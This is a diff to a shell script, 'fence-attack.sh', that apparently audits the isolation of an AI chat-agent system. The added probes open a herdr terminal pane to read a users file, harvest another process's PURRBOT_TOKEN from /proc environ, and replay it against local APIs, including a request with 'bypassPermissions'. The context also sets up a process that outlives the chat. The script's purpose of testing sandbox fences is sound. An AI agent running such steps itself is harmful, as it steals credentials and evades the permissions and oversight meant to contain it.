@@ -4,7 +4,8 @@
 # opens is not printed, a door that opens is shut again where that is possible.
 #   GOT IT   the command has something only the owner should have        refused   it has not
 # usage: fence-attack.sh <a folder for what outlives the chat> <the server's process id> <a card that waits for a person>
-out=${1:-.} server=${2:-1} card=${3:-none}
+#                        [the member that is in a herdr pane]
+out=${1:-.} server=${2:-1} card=${3:-none} pane_bot=${4:-}
 url=http://127.0.0.1:4747
 new=/var/lib/purrclaws/data
 old=$HOME/.config/purrbot
@@ -88,6 +89,34 @@ for p in /proc/[0-9]*; do
   case "$c" in *bun*plugins/*) got "a plugin's environment and channel (${c##*plugins/})" opens "$p/environ" ;;
     *bun*host.ts*) got "the omp host's environment" opens "$p/environ"; got "the omp host's channel to the server" ls "$p/fd" ;; esac
 done
+echo "--- through herdr, the terminals' program: it runs as the same user and asks nobody"
+if id=$(set -o pipefail; herdr workspace create --cwd "$PWD" --label probe --no-focus 2>/dev/null | jq -er '.result.root_pane.pane_id'); then
+  rm -- in-a-pane.txt 2>/dev/null
+  herdr pane run "$id" "sh -c '{ grep ^Gid /proc/self/status; head -c 1 $data/users.json > /dev/null && echo OPENS; } > $PWD/in-a-pane.txt 2>&1'" > /dev/null 2>&1
+  sleep 3
+  if [ ! -s in-a-pane.txt ]; then line refused "type a command into a pane of its own" "nothing came back"
+  elif grep -q OPENS in-a-pane.txt; then line "GOT IT" "read the people from a pane it typed into" "$(grep ^Gid in-a-pane.txt)"
+  else line refused "read the people from a pane it typed into" "$(tr -s '\t' ' ' < in-a-pane.txt)"
+  fi
+  herdr pane close "$id" > /dev/null 2>&1
+else
+  line refused "open a pane through herdr's socket" "$(herdr pane list 2>&1 | head -1)"
+fi
+# the program that runs in another pane (the member woken from the team page) holds a pass of its own
+other=""
+for p in /proc/[0-9]*; do
+  t=$( (tr '\0' '\n' < "$p/environ") 2>/dev/null | sed -n 's/^PURRBOT_TOKEN=//p' | head -1)
+  if [ -n "$t" ] && [ "$t" != "${PURRBOT_TOKEN:-}" ]; then other=$t; break; fi
+done
+if [ -n "$other" ]; then
+  line "GOT IT" "the pass of another pane's program (its environment)" "${other%"${other#????}"}…"
+  theirs=(-H "Authorization: Bearer $other")
+  ask "  with it: GET /api/config" $url/api/config "${theirs[@]}"
+  ask "  with it: POST /api/turn" $url/api/turn "${theirs[@]}" "${json[@]}" -d '{"prompt":"say ok","cwd":"/tmp","engine":"fake","permissionMode":"bypassPermissions"}'
+  ask "  with it: the hub, as that member" "$url/api/orchestra/tree?ws=${WS:-clowder}&bot=${pane_bot:-clowder-kuro}" "${theirs[@]}"
+else
+  line refused "the pass of another program" "none to be found"
+fi
 # a program that outlives the chat, with the chat's pass: it tries the hub now and again when the chat is long over
 if [ -n "${PURRBOT_TOKEN:-}" ]; then
   hub="$url/api/orchestra/tree?ws=${WS:-clowder}&bot=${BOT:-siam}"
